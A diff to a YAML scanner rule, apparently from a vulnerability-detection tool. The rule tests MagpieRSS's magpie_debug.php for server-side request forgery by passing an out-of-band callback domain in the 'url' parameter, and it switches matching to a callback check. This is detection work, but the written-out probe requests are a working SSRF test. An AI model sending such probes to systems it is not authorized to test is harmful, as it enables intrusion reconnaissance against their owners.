@@ -7,25 +7,28 @@ Enabled: true
 Level: critical
 RequestConfigs:
   - Method: GET
-    Url: '/usr/share/php/magpierss/scripts/magpie_debug.php%3furl=http://$oobDomain&ooo'
+    Url: /magpie_debug.php?url=http://$oobDomain&ooo=
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: 'nuclei 语料路径请求（已归一化）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    ExecuteCondition: isNotEmpty($oobDomain)
+    Remark: magpie_debug.php 的 url 参数未做校验即发起请求，反连域名收到回连即 SSRF 成立（原规则匹配 all 部位含 http，任何页面必命中）
   - Method: GET
-    Url: '/html/usr/share/php/magpierss/scripts/magpie_debug.php%3furl=http://$oobDomain&ooo'
+    Url: /html/usr/share/php/magpierss/scripts/magpie_debug.php?url=http://$oobDomain&ooo=
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: 'nuclei 语料路径请求（已归一化）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    ExecuteCondition: isNotEmpty($oobDomain)
+    Remark: Debian 包安装路径下的备选入口
 MatchRules:
-  - MatchType: text
-    ResponseIndex: -1
-    Target: all
-    Condition: contains_any
-    Content: |-
-      http
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    OobWaitMs: 8000
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 75
+Confidence: 70
 Author: TestSecScan
 CweId: 'CWE-918'
 CvssScore: '9.8'
@@ -42,6 +45,7 @@ Solution: |-
   限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  判定依据：反连平台收到目标对 $oobDomain 的 DNS/HTTP 回连
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=119498
 PocType: yaml
 PocNum: 2
